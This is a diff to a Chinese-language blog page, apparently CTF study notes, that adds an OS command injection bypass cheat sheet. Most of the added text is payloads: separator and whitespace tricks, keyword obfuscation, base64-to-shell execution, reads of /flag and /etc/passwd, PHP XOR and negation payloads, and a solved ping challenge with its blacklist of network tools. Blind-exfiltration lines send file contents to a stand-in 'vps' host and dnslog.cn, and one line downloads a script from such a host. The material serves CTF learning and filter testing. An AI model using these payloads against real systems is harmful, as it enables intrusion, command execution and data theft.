@@ -37,7 +37,7 @@
 <meta property="og:image" content="https://cdn.jsdelivr.net/gh/candyb0x/PicgoBed@main/typoraImg/202405231943396.jpeg">
 <meta property="og:image" content="https://cdn.jsdelivr.net/gh/candyb0x/PicgoBed@main/typoraImg/202405231943735.jpeg">
 <meta property="article:published_time" content="2026-04-28T13:02:52.000Z">
-<meta property="article:modified_time" content="2026-04-28T14:04:36.238Z">
+<meta property="article:modified_time" content="2026-11-17T13:57:22.012Z">
 <meta property="article:author" content="Zomnap">
 <meta name="twitter:card" content="summary_large_image">
 <meta name="twitter:image" content="https://cdn.jsdelivr.net/gh/candyb0x/PicgoBed@main/typoraImg/202405231942840.jpeg">
@@ -299,7 +299,7 @@
       <span class="post-meta mr-2">
         <i class="iconfont icon-chart"></i>
         
-          2.1k 字
+          3.8k 字
         
       </span>
     
@@ -310,7 +310,7 @@
         
         
         
-          18 分钟
+          32 分钟
         
       </span>
     
@@ -365,7 +365,7 @@
               <p id="updated-time" class="note note-info" style="">
                 
                   
-                    本文最后更新于 2026年4月28日 晚上
+                    本文最后更新于 2026年11月17日 晚上
                   
                 
               </p>
@@ -583,6 +583,209 @@
 
 <h3 id="mawk"><a href="#mawk" class="headerlink" title="mawk"></a>mawk</h3><figure class="highlight awk"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs awk">mawk <span class="hljs-string">&#x27;//&#x27;</span> <span class="hljs-regexp">/root/</span>flag.txt<br></code></pre></td></tr></table></figure>
 
+
+
+<h2 id="命令执行（OS-Command-Injection）绕过速查"><a href="#命令执行（OS-Command-Injection）绕过速查" class="headerlink" title="命令执行（OS Command Injection）绕过速查"></a>命令执行（OS Command Injection）绕过速查</h2><blockquote>
+<p>订单式排查：先确定 <strong>哪些字符&#x2F;词被拦</strong>，再选对应绕过层。顺序永远是 分隔符 → 空格 → 命令名 → 特殊字符 → 回显通道。</p>
+</blockquote>
+<h3 id="0-先判断过滤层级"><a href="#0-先判断过滤层级" class="headerlink" title="0. 先判断过滤层级"></a>0. 先判断过滤层级</h3><figure class="highlight routeros"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs routeros">?<span class="hljs-attribute">host</span>=127.0.0.1;id          # 通不过 → 拦 ;<br>?<span class="hljs-attribute">host</span>=127.0.0.1%0aid        # 通了   → 只拦显式字符，换行没管<br>?<span class="hljs-attribute">host</span>=127.0.0.1;id          # 通不过，但 ;whoami 通得过 → 说明是词级黑名单，不是字符白名单<br>?<span class="hljs-attribute">host</span>=127.0.0.1;c at        # 通得过但执行失败 → 说明是<span class="hljs-string">&quot;拼接后匹配&quot;</span>的正则<br></code></pre></td></tr></table></figure>
+
+<p>三种典型实现：</p>
+<table>
+<thead>
+<tr>
+<th>实现</th>
+<th>特征</th>
+<th>突破口</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>字符白名单</td>
+<td><code>;</code> <code>|</code> <code>&amp;</code> 全死</td>
+<td>换行 <code>%0a</code>、<code>%0d%0a</code></td>
+</tr>
+<tr>
+<td>词级黑名单 <code>\b(cat|ls)\b</code></td>
+<td><code>cat</code> 死、<code>concat</code> 活、<code>/bin/cat</code> 可能死</td>
+<td>通配符、等价命令、路径变形</td>
+</tr>
+<tr>
+<td>只做 <code>str_replace</code> 删词</td>
+<td>删掉 <code>cat</code> 后拼出新词</td>
+<td><code>&lt;scr&lt;script&gt;ipt&gt;</code> 式嵌套、大小写</td>
+</tr>
+</tbody></table>
+<h3 id="1-分隔符"><a href="#1-分隔符" class="headerlink" title="1. 分隔符"></a>1. 分隔符</h3><figure class="highlight xquery"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs xquery"><span class="hljs-number">1</span><span class="hljs-built_in">;id</span>            条件无关，总是执行<br><span class="hljs-number">1</span><span class="hljs-built_in">|id</span>            管道，前输出作为后输入<br><span class="hljs-number">1</span>|<span class="hljs-built_in">|id</span>           前面失败才执行<br><span class="hljs-number">1</span>&amp;<span class="hljs-built_in">&amp;id</span>           前面成功才执行<br><span class="hljs-number">1</span><span class="hljs-built_in">&amp;id</span>            后台并行<br><span class="hljs-number">1</span><span class="hljs-meta">%0aid</span>          换行（最常被漏）<br><span class="hljs-number">1</span><span class="hljs-meta">%0d</span><span class="hljs-meta">%0aid</span>       CRLF<br><span class="hljs-number">1</span><span class="hljs-built_in">`id</span>`           反引号，命令替换<br><span class="hljs-number">1</span>$<span class="hljs-built_in">(id</span>)          $()，命令替换<br></code></pre></td></tr></table></figure>
+
+<blockquote>
+<p><code>&amp;&amp;</code> 常用于”前面 ping 报错导致后面不执行”的场景——这时优先 <code>;</code> 或 <code>%0a</code>。</p>
+</blockquote>
+<h3 id="2-空格被拦"><a href="#2-空格被拦" class="headerlink" title="2. 空格被拦"></a>2. 空格被拦</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">cat</span><span class="hljs-variable">$&#123;IFS&#125;</span>/flag<br><span class="hljs-built_in">cat</span><span class="hljs-variable">$IFS</span>/flag<br><span class="hljs-built_in">cat</span>$IFS<span class="hljs-variable">$9</span>/flag<br>&#123;<span class="hljs-built_in">cat</span>,/flag&#125;              <span class="hljs-comment"># bash 花括号展开，自动加空格</span><br><span class="hljs-built_in">cat</span>%09/flag              <span class="hljs-comment"># tab</span><br><span class="hljs-built_in">cat</span>%0a/flag              <span class="hljs-comment"># 换行当空白</span><br><span class="hljs-built_in">cat</span>&lt;/flag                <span class="hljs-comment"># 重定向代替空格</span><br><span class="hljs-built_in">cat</span>&lt;&gt;/flag<br>X=$<span class="hljs-string">&#x27;\x20&#x27;</span>;<span class="hljs-built_in">cat</span><span class="hljs-variable">$X</span>/flag<br><span class="hljs-variable">$&#123;IFS:0:1&#125;</span>               <span class="hljs-comment"># 从 IFS 里切一个字符出来</span><br><span class="hljs-built_in">cat</span> /flag  →  <span class="hljs-built_in">cat</span><span class="hljs-variable">$&#123;IFS:0:1&#125;</span>/flag<br></code></pre></td></tr></table></figure>
+
+<h3 id="3-命令名（关键字）被拦"><a href="#3-命令名（关键字）被拦" class="headerlink" title="3. 命令名（关键字）被拦"></a>3. 命令名（关键字）被拦</h3><p><strong>3.1 等价命令替换 —— cat 的替身</strong></p>
+<table>
+<thead>
+<tr>
+<th>用途</th>
+<th>命令</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>直接输出</td>
+<td><code>tac</code> <code>nl</code> <code>head</code> <code>tail</code> <code>more</code> <code>less</code> <code>sort</code> <code>uniq</code> <code>rev</code> <code>paste</code> <code>cut -c1-999</code> <code>dd if=</code> <code>expand</code> <code>fmt</code> <code>fold -w 999</code> <code>pr</code> <code>column</code> <code>iconv -f utf8</code> <code>diff /dev/null</code> <code>comm -12</code></td>
+</tr>
+<tr>
+<td>编码输出</td>
+<td><code>od -c</code> <code>xxd</code> <code>hexdump -C</code> <code>strings</code> <code>base32</code> <code>uuencode</code> <code>gzip -dc</code> <code>bzip2 -dc</code> <code>xz -dc</code> <code>zip -p</code> <code>tar -xOf</code></td>
+</tr>
+<tr>
+<td>过滤输出</td>
+<td><code>grep &#39;.*&#39;</code> <code>grep -v 无</code> <code>sed -n p</code> <code>sed &#39;&#39;</code> <code>awk 1</code> <code>awk &#39;{print}&#39;</code></td>
+</tr>
+<tr>
+<td>编辑器</td>
+<td><code>vi</code> <code>vim</code> <code>nano</code> <code>ed</code> <code>ex</code> <code>emacs</code></td>
+</tr>
+<tr>
+<td>解释器</td>
+<td><code>python3 -c</code> <code>perl -ne</code> <code>php -r</code> <code>ruby -e</code> <code>node -e</code> <code>lua</code></td>
+</tr>
+<tr>
+<td>其它</td>
+<td><code>cp /fla* /dev/stdout</code> <code>install -m 644 /fla* /dev/stdout</code> <code>tee</code> <code>jq -R .</code> <code>find / -exec</code> <code>xargs</code></td>
+</tr>
+</tbody></table>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">tac</span> /flag<br><span class="hljs-built_in">nl</span> /flag<br><span class="hljs-built_in">sort</span> /flag<br>rev /flag | rev<br><span class="hljs-built_in">cut</span> -c1-999 /flag<br><span class="hljs-built_in">dd</span> <span class="hljs-keyword">if</span>=/flag<br>diff /dev/null /flag        <span class="hljs-comment"># 每行带 &gt; 前缀</span><br><span class="hljs-built_in">uniq</span> /flag<br><span class="hljs-built_in">wc</span> -c /flag                 <span class="hljs-comment"># 至少能看出长度</span><br><span class="hljs-built_in">base32</span> /flag<br></code></pre></td></tr></table></figure>
+
+<p><strong>3.2 路径与通配符</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">cat</span> /fla*            <span class="hljs-comment"># 最短</span><br><span class="hljs-built_in">cat</span> /fl?g<br><span class="hljs-built_in">cat</span> /f*<br><span class="hljs-built_in">cat</span> /[f]lag<br><span class="hljs-built_in">cat</span> /???             <span class="hljs-comment"># 目录下的文件</span><br>/???/c?t /etc/passwd <span class="hljs-comment"># /bin/cat</span><br>/bin/c?t /flag<br>/bin/c*t /flag<br>/bin/c[a]t /flag<br><span class="hljs-built_in">cat</span> /etc/passwd      →  <span class="hljs-built_in">cat</span> /etc/p*sswd   <span class="hljs-built_in">cat</span> /e[tc]/passwd<br></code></pre></td></tr></table></figure>
+
+<p><strong>3.3 打断词形</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs bash">c<span class="hljs-string">&#x27;a&#x27;</span>t /flag          <span class="hljs-comment"># 单引号</span><br>c<span class="hljs-string">&quot;a&quot;</span>t /flag          <span class="hljs-comment"># 双引号</span><br>ca\t /flag           <span class="hljs-comment"># 反斜杠</span><br><span class="hljs-built_in">who</span><span class="hljs-variable">$@ami</span>             <span class="hljs-comment"># bash 忽略 $@</span><br>c<span class="hljs-variable">$@at</span> /flag<br>wh\o\am\i<br></code></pre></td></tr></table></figure>
+
+<p><strong>3.4 变量拼接</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs bash">a=ca;b=t;$a<span class="hljs-variable">$b</span> /flag<br>a=fl;b=ag;<span class="hljs-built_in">cat</span> /$a<span class="hljs-variable">$b</span><br>x=/flag;<span class="hljs-built_in">cat</span> <span class="hljs-variable">$x</span><br></code></pre></td></tr></table></figure>
+
+<p><strong>3.5 从环境变量里切字符</strong>（字符级白名单的最强绕法）</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">echo</span> <span class="hljs-variable">$&#123;PATH:0:1&#125;</span>          <span class="hljs-comment"># /    （PATH 第一个字符）</span><br><span class="hljs-built_in">cat</span> <span class="hljs-variable">$&#123;PATH:0:1&#125;</span>fl<span class="hljs-variable">$&#123;PATH:0:1&#125;</span>ag      <span class="hljs-comment"># /fl/ag 不对，仅示意</span><br><span class="hljs-built_in">cat</span> <span class="hljs-variable">$&#123;HOME:0:1&#125;</span>flag       <span class="hljs-comment"># /flag</span><br><span class="hljs-built_in">echo</span> <span class="hljs-variable">$&#123;LS_COLORS:10:1&#125;</span>    <span class="hljs-comment"># ;    （常用来补分号）</span><br><span class="hljs-variable">$&#123;PWD:0:1&#125;</span>                <span class="hljs-comment"># /</span><br></code></pre></td></tr></table></figure>
+
+<p><strong>3.6 编码执行</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-built_in">echo</span> Y2F0IC9mbGFn | <span class="hljs-built_in">base64</span> -d | sh<br><span class="hljs-built_in">echo</span> 636174202f666c6167 | xxd -r -p | sh<br>$(<span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;\x63\x61\x74&#x27;</span>) /flag            <span class="hljs-comment"># printf 出 cat</span><br>$<span class="hljs-string">&#x27;\143\141\164&#x27;</span> /flag                     <span class="hljs-comment"># 八进制转义</span><br><span class="hljs-built_in">echo</span> <span class="hljs-string">&quot;cat /flag&quot;</span> | sh<br></code></pre></td></tr></table></figure>
+
+<p><strong>3.7 大小写 &#x2F; ASCII 移位</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash">$(<span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;[A-Z]&#x27;</span> <span class="hljs-string">&#x27;[a-z]&#x27;</span> &lt;&lt;&lt; <span class="hljs-string">&#x27;CAT&#x27;</span>) /flag<br>$(<span class="hljs-built_in">tr</span> <span class="hljs-string">&#x27;!-&#125;&#x27;</span> <span class="hljs-string">&#x27;&quot;-~&#x27;</span> &lt;&lt;&lt; <span class="hljs-string">&#x27;dct&#x27;</span>) /flag         <span class="hljs-comment"># 字母整体 -1</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="4-特殊字符被拦"><a href="#4-特殊字符被拦" class="headerlink" title="4. 特殊字符被拦"></a>4. 特殊字符被拦</h3><table>
+<thead>
+<tr>
+<th>被拦</th>
+<th>替代</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/</code></td>
+<td><code>${PATH:0:1}</code>、<code>${HOME:0:1}</code>、<code>cd ..</code> 后用相对路径</td>
+</tr>
+<tr>
+<td><code>.</code></td>
+<td><code>?</code>（<code>/???/???</code>）、<code>[.]</code></td>
+</tr>
+<tr>
+<td><code>-</code></td>
+<td><code>?</code>、用长选项</td>
+</tr>
+<tr>
+<td><code>;</code></td>
+<td><code>%0a</code>、<code>%0d%0a</code>、<code>|</code>、<code>&amp;&amp;</code></td>
+</tr>
+<tr>
+<td><code>|</code></td>
+<td><code>$( )</code>、反引号、写文件后 <code>source</code>、<code>;</code></td>
+</tr>
+<tr>
+<td><code>&amp;</code></td>
+<td><code>;</code>、<code>%0a</code></td>
+</tr>
+<tr>
+<td><code>&gt;</code></td>
+<td><code>tee</code>、<code>dd of=</code>、<code>cp /dev/stdin</code></td>
+</tr>
+<tr>
+<td><code>$</code></td>
+<td>几乎无解——变量&#x2F;切片&#x2F;命令替换全废，只能靠 glob + 等价命令</td>
+</tr>
+<tr>
+<td><code>&#39;</code> <code>&quot;</code></td>
+<td><code>\</code> 转义、<code>$&#39;\x20&#39;</code>、十六进制编码</td>
+</tr>
+<tr>
+<td><code>(</code> <code>)</code></td>
+<td><code>$&#39;...&#39;</code>、<code>printf</code>、<code>eval</code></td>
+</tr>
+</tbody></table>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># &gt; 被拦时写文件</span><br><span class="hljs-built_in">echo</span> hello | <span class="hljs-built_in">tee</span> /var/www/html/a.txt<br><span class="hljs-built_in">dd</span> of=/var/www/html/a.txt &lt;&lt;&lt; <span class="hljs-string">&quot;hello&quot;</span><br><span class="hljs-built_in">cp</span> /dev/stdin /var/www/html/a.txt &lt;&lt;&lt; <span class="hljs-string">&quot;hello&quot;</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="5-无回显（blind）"><a href="#5-无回显（blind）" class="headerlink" title="5. 无回显（blind）"></a>5. 无回显（blind）</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># 1) 写进 web 可访问目录</span><br>;<span class="hljs-built_in">id</span> &gt; /var/www/html/o.txt<br>;<span class="hljs-built_in">id</span> | <span class="hljs-built_in">tee</span> /var/www/html/o.txt<br>;<span class="hljs-built_in">cut</span> -c1-999 /flag &gt; /var/www/html/o.txt<br><br><span class="hljs-comment"># 2) 写进已存在的可读日志（本题的通道）</span><br>;<span class="hljs-built_in">cut</span> -c1-999 /fla*        <span class="hljs-comment"># 结果落 /var/www/html/logs/result.log</span><br><br><span class="hljs-comment"># 3) DNS 外带</span><br>;ping -c1 `<span class="hljs-built_in">whoami</span>`.abc.dnslog.cn<br>;nslookup $(<span class="hljs-built_in">id</span>|<span class="hljs-built_in">base64</span> -w0|<span class="hljs-built_in">tr</span> -d =).abc.dnslog.cn<br><br><span class="hljs-comment"># 4) HTTP 外带</span><br>;curl http://vps/$(<span class="hljs-built_in">cat</span> /flag|<span class="hljs-built_in">base64</span> -w0)<br>;wget -qO- http://vps/$(<span class="hljs-built_in">cat</span> /flag|<span class="hljs-built_in">base64</span> -w0)<br><br><span class="hljs-comment"># 5) 时间盲注（什么都没有时）</span><br>;<span class="hljs-built_in">sleep</span> 5<br>;<span class="hljs-keyword">if</span> [ $(<span class="hljs-built_in">cut</span> -c1 /flag) = M ]; <span class="hljs-keyword">then</span> <span class="hljs-built_in">sleep</span> 5; <span class="hljs-keyword">fi</span><br>;ping -c 10 127.0.0.1<br><br><span class="hljs-comment"># 6) 报错回显（把内容塞进 stderr）</span><br>;file -f /flag<br>;apache2 -f /flag<br>;<span class="hljs-built_in">date</span> -f /flag<br>;gzip -t /flag<br></code></pre></td></tr></table></figure>
+
+<h3 id="6-长度限制"><a href="#6-长度限制" class="headerlink" title="6. 长度限制"></a>6. 长度限制</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs bash">;&gt;a                  <span class="hljs-comment"># 建空文件</span><br>;<span class="hljs-built_in">echo</span> 123&gt;&gt;a         <span class="hljs-comment"># 追加</span><br>;sh a                <span class="hljs-comment"># 执行攒好的脚本</span><br>;wget vps/1 -O a     <span class="hljs-comment"># 直接下载</span><br></code></pre></td></tr></table></figure>
+
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash"><span class="hljs-comment"># 用通配符把长路径缩短</span><br>/???/???/c?t /????   <span class="hljs-comment"># /usr/bin/cat /flag（视目录结构）</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="7-无字母数字（PHP-命令执行）"><a href="#7-无字母数字（PHP-命令执行）" class="headerlink" title="7. 无字母数字（PHP 命令执行）"></a>7. 无字母数字（PHP 命令执行）</h3><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs php"><span class="hljs-comment">// 异或</span><br><span class="hljs-meta">&lt;?php</span> <span class="hljs-variable">$_</span>=(<span class="hljs-string">&#x27;%01&#x27;</span>^<span class="hljs-string">&#x27;`&#x27;</span>);<span class="hljs-variable">$__</span>=(<span class="hljs-string">&#x27;%13&#x27;</span>^<span class="hljs-string">&#x27;`&#x27;</span>);<span class="hljs-title function_ invoke__">system</span>(<span class="hljs-variable">$_</span>.<span class="hljs-variable">$__</span>);<br><span class="hljs-comment">// 取反</span><br><span class="hljs-meta">&lt;?php</span> <span class="hljs-variable">$__</span>=(<span class="hljs-string">&#x27;&gt;&#x27;</span>&gt;<span class="hljs-string">&#x27;&lt;&#x27;</span>)+(<span class="hljs-string">&#x27;&gt;&#x27;</span>&gt;<span class="hljs-string">&#x27;&lt;&#x27;</span>);  <span class="hljs-comment">// 2</span><br><span class="hljs-title function_ invoke__">system</span>(~<span class="hljs-string">&#x27;%8f%97%8f%96%91%99%90&#x27;</span>);<span class="hljs-comment">// system</span><br><span class="hljs-comment">// 自增（PHP 字符串自增）</span><br><span class="hljs-meta">&lt;?php</span> <span class="hljs-variable">$a</span>=<span class="hljs-string">&#x27;a&#x27;</span>;<span class="hljs-variable">$a</span>++;  <span class="hljs-comment">// b</span><br></code></pre></td></tr></table></figure>
+
+<h3 id="8-实战对照：get-gl4g-php-那道-ping-题"><a href="#8-实战对照：get-gl4g-php-那道-ping-题" class="headerlink" title="8. 实战对照：get_gl4g.php 那道 ping 题"></a>8. 实战对照：<code>get_gl4g.php</code> 那道 ping 题</h3><p>黑名单（词级 <code>\b(...)\b</code> + 字符类）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><code class="hljs bash">flag <span class="hljs-built_in">cat</span> <span class="hljs-built_in">tac</span> <span class="hljs-built_in">head</span> <span class="hljs-built_in">tail</span> more less <span class="hljs-built_in">nl</span> <span class="hljs-built_in">od</span> xxd hexdump <span class="hljs-built_in">base64</span> strings grep awk sed<br><span class="hljs-built_in">cp</span> <span class="hljs-built_in">mv</span> <span class="hljs-built_in">rm</span> <span class="hljs-built_in">ln</span> find xargs <span class="hljs-built_in">ls</span> <span class="hljs-built_in">dir</span> tree wget curl nc ncat netcat telnet socat<br>ssh scp bash sh zsh dash php python3 python perl ruby lua <span class="hljs-built_in">env</span> <span class="hljs-built_in">export</span> <span class="hljs-built_in">declare</span> <span class="hljs-built_in">eval</span><br>[` $ ( ) &#123; &#125; &lt; &gt; | &amp; <span class="hljs-string">&#x27; &quot; \]</span><br></code></pre></td></tr></table></figure>
+
+<p><strong>可直接用的（已实测）</strong></p>
+<figure class="highlight accesslog"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><code class="hljs accesslog"><span class="hljs-number">127.0.0.1</span>;id<br><span class="hljs-number">127.0.0.1</span>;echo /*                     → /bin /boot ... /flag<br><span class="hljs-number">127.0.0.1</span>;cut -c1-<span class="hljs-number">999</span> /fla*           → flag<br><span class="hljs-number">127.0.0.1</span>;uniq /fla*<br><span class="hljs-number">127.0.0.1</span>;wc -c /fla*                 → <span class="hljs-number">43</span> /flag<br><span class="hljs-number">127.0.0.1</span>%0acut -c1-<span class="hljs-number">60</span> /fla*          → 换行分隔<br><span class="hljs-number">127.0.0.1</span>;cut -c1-<span class="hljs-number">60</span> /<span class="hljs-string">[f]</span>lag          → 字符类绕词<br></code></pre></td></tr></table></figure>
+
+<p><strong>这道题的关键约束</strong></p>
+<table>
+<thead>
+<tr>
+<th>被拦</th>
+<th>后果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>$</code></td>
+<td><code>${IFS}</code>、变量拼接、命令替换、<code>${PATH:0:1}</code> 全部失效</td>
+</tr>
+<tr>
+<td><code>()</code> <code>`</code></td>
+<td>无法 <code>$()</code>&#x2F;反引号做内联执行</td>
+</tr>
+<tr>
+<td><code>{}</code></td>
+<td>无法花括号展开 <code>{cat,/flag}</code></td>
+</tr>
+<tr>
+<td><code>&lt;</code> <code>&gt;</code></td>
+<td>无法重定向，写文件只能靠 <code>tee</code>&#x2F;<code>dd of=</code></td>
+</tr>
+<tr>
+<td><code>|</code> <code>&amp;</code></td>
+<td>无法管道、无法 <code>&amp;&amp;</code>、无法 <code>2&gt;&amp;1</code></td>
+</tr>
+<tr>
+<td><code>&#39;</code> <code>&quot;</code> <code>\</code></td>
+<td>无法引号打断、无法 <code>ca\t</code></td>
+</tr>
+</tbody></table>
+<p>→ <strong>只剩 <code>;</code> + 空格 + glob + 等价命令</strong>，这是唯一可行路径。</p>
+<p><strong>边界利用</strong>：正则用 <code>\b</code>，所以下面这些都能过（虽然不能读文件，但能补信息）</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs bash">lsblk lsof lsattr lsmod findmnt <span class="hljs-built_in">basename</span> <span class="hljs-built_in">dirname</span> tar <span class="hljs-built_in">stat</span> file <span class="hljs-built_in">wc</span> <span class="hljs-built_in">du</span> <span class="hljs-built_in">md5sum</span> <span class="hljs-built_in">sha1sum</span> <span class="hljs-built_in">cksum</span> namei <span class="hljs-built_in">realpath</span><br><span class="hljs-built_in">basename</span> /fla*        → flag<br><span class="hljs-built_in">dirname</span> /fla*         → /<br><span class="hljs-built_in">stat</span> -c %n /*         → 一行一个路径<br><span class="hljs-built_in">du</span> -sh /*             → 带大小，快速定位 flag<br></code></pre></td></tr></table></figure>
+
+<p><strong>回显通道</strong>：<code>shell_exec</code> 结果写 <code>/var/www/html/logs/result.log</code>（web 可读），所以 <code>GET /logs/result.log?r=随机数</code> 就是回显。注意加随机参数破缓存。</p>
+<h3 id="9-一页速查"><a href="#9-一页速查" class="headerlink" title="9. 一页速查"></a>9. 一页速查</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs bash">; %0a %0d%0a &amp;&amp; || &amp; | ` $()        分隔/执行<br><span class="hljs-variable">$&#123;IFS&#125;</span> $IFS<span class="hljs-variable">$9</span> &#123;a,b&#125; %09 &lt;           空格<br>c<span class="hljs-string">&#x27;a&#x27;</span>t c<span class="hljs-string">&quot;a&quot;</span>t ca\t c<span class="hljs-variable">$@at</span> [$]          打断词形<br>c?t c*t /???/c?t /[f]lag            通配符<br><span class="hljs-variable">$&#123;PATH:0:1&#125;</span> <span class="hljs-variable">$&#123;LS_COLORS:10:1&#125;</span>       切字符<br>a=ca;b=t;$a<span class="hljs-variable">$b</span>                       拼接<br><span class="hljs-built_in">base64</span> -d | sh / xxd -r -p | sh     编码<br><span class="hljs-built_in">tac</span> <span class="hljs-built_in">nl</span> <span class="hljs-built_in">sort</span> <span class="hljs-built_in">uniq</span> rev <span class="hljs-built_in">cut</span> <span class="hljs-built_in">dd</span> diff    读文件<br><span class="hljs-built_in">echo</span> /* <span class="hljs-built_in">stat</span> -c %n /* file /*       列目录<br><span class="hljs-built_in">tee</span> /dd of=                         写文件<br>ping `<span class="hljs-built_in">whoami</span>`.dnslog / <span class="hljs-built_in">sleep</span> 5      盲打外带<br></code></pre></td></tr></table></figure>
+
+<p>参考：</p>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection">https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection</a></li>
+<li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/os-command-injection">https://portswigger.net/web-security/os-command-injection</a></li>
+<li><a target="_blank" rel="noopener" href="https://gtfobins.github.io/">https://gtfobins.github.io/</a></li>
+<li><a target="_blank" rel="noopener" href="https://louie.rocks/Learning/HTB-Academy---Command-Injections">https://louie.rocks/Learning/HTB-Academy---Command-Injections</a></li>
+</ul>
 
                 
               </div>
@@ -984,8 +1187,8 @@
 
   <script src="/js/navbar-hide.js"></script>
